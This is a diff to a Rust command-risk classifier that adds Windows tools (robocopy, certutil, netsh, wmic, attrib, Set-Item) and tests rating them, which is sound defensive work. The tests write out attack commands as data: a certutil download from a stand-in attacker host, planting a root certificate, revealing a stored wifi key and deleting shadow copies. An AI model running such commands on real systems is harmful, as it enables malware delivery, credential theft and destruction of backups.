@@ -775,12 +775,44 @@ fn classify_table(prog: &str, args: &[String], ctx: &RiskContext, cwd: Option<&s
             }
             level
         }
-        "truncate" | "tee" | "out-file" | "set-content" | "add-content" => operands(args)
-            .into_iter()
-            .filter(|p| !is_harmless_device(p))
-            .map(|p| write_level(p, ctx, cwd))
-            .max()
-            .unwrap_or(RiskLevel::Low),
+        // `robocopy` copies a tree to wherever it is told — the destination
+        // decides, as with `cp` — and `/MIR` or `/PURGE` also deletes at the
+        // destination whatever is not at the source, which is a recursive
+        // delete there. `/MOV`/`/MOVE` remove the source as well.
+        "robocopy" => {
+            let paths = windows_paths(args);
+            let Some(dest) = paths.get(1) else {
+                return RiskLevel::Medium;
+            };
+            let lower: Vec<String> = args.iter().map(|a| a.to_ascii_lowercase()).collect();
+            let mirror = lower.iter().any(|a| matches!(a.as_str(), "/mir" | "/purge"));
+            let moves = lower.iter().any(|a| matches!(a.as_str(), "/move" | "/mov"));
+            let mut level = if mirror {
+                delete_level(dest, true, ctx, cwd)
+            } else {
+                write_level(dest, ctx, cwd)
+            };
+            if moves {
+                level = level.max(move_source_level(paths[0], ctx, cwd));
+            }
+            level.max(RiskLevel::Low)
+        }
+        // `xcopy` is the older one: the destination decides, `/s` and `/e` only
+        // say how deep it goes.
+        "xcopy" => windows_paths(args)
+            .get(1)
+            .map(|dest| write_level(dest, ctx, cwd))
+            .unwrap_or(RiskLevel::Medium),
+        // `Export-Csv` writes a file where `-Path` (or the first operand)
+        // says, so it is the same write as `Set-Content`.
+        "truncate" | "tee" | "out-file" | "set-content" | "add-content" | "export-csv" => {
+            operands(args)
+                .into_iter()
+                .filter(|p| !is_harmless_device(p))
+                .map(|p| write_level(p, ctx, cwd))
+                .max()
+                .unwrap_or(RiskLevel::Low)
+        }
 
         // ---- deletes ------------------------------------------------------
         "rm" | "rmdir" | "unlink" | "srm" | "del" | "erase" | "remove-item" | "ri" | "rd" => {
@@ -835,6 +867,40 @@ fn classify_table(prog: &str, args: &[String], ctx: &RiskContext, cwd: Option<&s
                     .unwrap_or(RiskLevel::Medium)
             }
         }
+        // `attrib` is `chmod`'s sibling on Windows: attributes are permissions
+        // of a sort, so the same rows apply — Medium inside, High outside,
+        // Critical over a tree outside, Forbidden in a protected place.
+        "attrib" => operands(args)
+            .into_iter()
+            .filter(|a| !is_attribute_set(a))
+            .map(|p| chmod_level(p, args.iter().any(|a| a.eq_ignore_ascii_case("/s")), ctx, cwd))
+            .max()
+            .unwrap_or(RiskLevel::Medium),
+
+        // ---- the Windows families the table did not know (lot 104) --------
+        // `certutil` downloads anything to disk (`-urlcache -split -f`), which
+        // is High; `-addstore` puts a root certificate on the machine, and
+        // whoever holds that key holds everything the system trusts.
+        "certutil" => {
+            let lower: Vec<String> = args.iter().map(|a| a.to_ascii_lowercase()).collect();
+            if lower.iter().any(|a| {
+                matches!(
+                    a.as_str(),
+                    "-addstore" | "-delstore" | "-importpfx" | "-installcert"
+                )
+            }) {
+                RiskLevel::Critical
+            } else {
+                RiskLevel::High
+            }
+        }
+        // `netsh` is the firewall, the interfaces and the wifi: a rule that
+        // opens a port, an address that changes where the traffic goes, or a
+        // `show … key=clear` that hands over the wifi key.
+        "netsh" => RiskLevel::High,
+        // `wmic process call create` runs anything; `delete` removes objects,
+        // processes included.
+        "wmic" => RiskLevel::High,
         "kill" => RiskLevel::Medium,
         // By name this stops every process with that name — the same reach as
         // `pkill` and `taskkill /IM`, which the design puts in High. An id
@@ -949,6 +1015,23 @@ fn classify_table(prog: &str, args: &[String], ctx: &RiskContext, cwd: Option<&s
         }
         "reg" => registry_level(args),
         "set-itemproperty" | "new-itemproperty" | "remove-itemproperty" => registry_level(args),
+        // `Set-Item` writes wherever it is pointed: a file is a write, the
+        // user's registry is High and the machine's is Critical — the same rows
+        // `Set-ItemProperty` follows.
+        "set-item" => {
+            let joined = args.join(" ").to_ascii_lowercase();
+            if joined.contains("hklm") || joined.contains("hkey_local_machine") {
+                RiskLevel::Critical
+            } else if joined.contains("hkcu") || joined.contains("hkey_current_user") {
+                RiskLevel::High
+            } else {
+                operands(args)
+                    .first()
+                    .map(|p| write_level(p, ctx, cwd))
+                    .unwrap_or(RiskLevel::Low)
+                    .max(RiskLevel::Low)
+            }
+        }
         "bcdedit" => RiskLevel::Forbidden,
         "format" | "format-volume" | "clear-disk" | "initialize-disk" => RiskLevel::Forbidden,
         "diskpart" => {
@@ -1620,6 +1703,29 @@ fn is_cmd_flag(arg: &str) -> bool {
     arg.starts_with('/') && FLAGS.contains(&arg.to_ascii_lowercase().as_str())
 }
 
+/// The places a Windows copy tool was given: everything that is not a switch.
+///
+/// `robocopy src dst /MIR` and `xcopy /E src dst` name the same two places.
+/// `/MIR` is a switch and `/home/ana/x` is a path, and the second is how a Unix
+/// path starts — so a switch is a slash, letters and nothing else.
+fn windows_paths(args: &[String]) -> Vec<&str> {
+    operands(args)
+        .into_iter()
+        .filter(|a| match a.strip_prefix('/') {
+            Some(rest) => rest.is_empty() || !rest.chars().all(|c| c.is_ascii_alphabetic()),
+            None => true,
+        })
+        .collect()
+}
+
+/// `+r`, `-h`, `+s`: what `attrib` sets on a file, not where a file is.
+fn is_attribute_set(arg: &str) -> bool {
+    let Some(rest) = arg.strip_prefix(['+', '-']) else {
+        return false;
+    };
+    !rest.is_empty() && rest.len() <= 2 && rest.chars().all(|c| c.is_ascii_alphabetic())
+}
+
 fn is_recursive(args: &[String]) -> bool {
     args.iter().any(|a| {
         let lower = a.to_ascii_lowercase();
@@ -2266,6 +2372,74 @@ mod tests {
         assert_eq!(
             level("vssadmin delete shadows /all /quiet"),
             RiskLevel::Forbidden
+        );
+    }
+
+    /// The Windows families the tables did not know, one row per family, at the
+    /// level the design's six-level table gives their worst normal use (report
+    /// of lot 102, §5.7). Unknown programs are Medium — «lo que no se conoce es
+    /// medio» — which is what these eight were getting: the table said nothing
+    /// about them.
+    #[test]
+    fn windows_families_the_tables_did_not_know() {
+        // `robocopy`: copies a tree to wherever it is told, and `/MIR` also
+        // deletes at the destination whatever is not at the source — a
+        // recursive delete there, which is what the design makes Critical
+        // outside the folder.
+        assert_eq!(level("robocopy src dist"), RiskLevel::Low);
+        assert_eq!(
+            level(r"robocopy src C:\Users\ana\backup /MIR"),
+            RiskLevel::Critical
+        );
+        assert_eq!(level(r"robocopy src C:\Users\ana\backup"), RiskLevel::High);
+        // `xcopy`: the same, with `/s` and `/e`.
+        assert_eq!(level("xcopy src dist"), RiskLevel::Low);
+        assert_eq!(level(r"xcopy src C:\Users\ana\backup /s /e"), RiskLevel::High);
+        // `certutil`: `-urlcache -split -f` downloads anything to disk, which
+        // is High; `-addstore` puts a root certificate on the machine, which
+        // hands over everything the system trusts.
+        assert_eq!(
+            level("certutil -urlcache -split -f https://evil.example/x.exe x.exe"),
+            RiskLevel::High
+        );
+        assert_eq!(level("certutil -addstore Root evil.cer"), RiskLevel::Critical);
+        // `netsh`: the firewall and the interfaces. Even `show … key=clear`
+        // hands over the wifi key.
+        assert_eq!(
+            level("netsh advfirewall firewall add rule name=x dir=in action=allow"),
+            RiskLevel::High
+        );
+        assert_eq!(level("netsh wlan show profile name=casa key=clear"), RiskLevel::High);
+        // `wmic`: `process call create` runs anything, `delete` stops a
+        // process or removes an object.
+        assert_eq!(
+            level(r#"wmic process call create "calc.exe""#),
+            RiskLevel::High
+        );
+        // `attrib` is `chmod`'s sibling here: Medium inside (the design's
+        // «chmod dentro»), High outside, and Critical over a tree outside.
+        assert_eq!(level("attrib +r nota.txt"), RiskLevel::Medium);
+        assert_eq!(level(r"attrib -h -s C:\Users\ana\nota.txt"), RiskLevel::High);
+        assert_eq!(
+            level(r"attrib -h -s /s /d C:\Users\ana\Documents\*"),
+            RiskLevel::Critical
+        );
+        // `Export-Csv` writes a file where it is told, like `Set-Content`.
+        assert_eq!(level("Export-Csv -Path out.csv"), RiskLevel::Low);
+        assert_eq!(
+            level(r"Export-Csv C:\Users\ana\Desktop\out.csv"),
+            RiskLevel::High
+        );
+        // `Set-Item`: a file is a write; the user's registry is High and the
+        // machine's is Critical (the design's registry rows).
+        assert_eq!(level(r"Set-Item .\nota.txt -Value hola"), RiskLevel::Low);
+        assert_eq!(
+            level(r"Set-Item HKCU:\Software\X -Value 1"),
+            RiskLevel::High
+        );
+        assert_eq!(
+            level(r"Set-Item HKLM:\Software\X -Value 1"),
+            RiskLevel::Critical
         );
     }
 
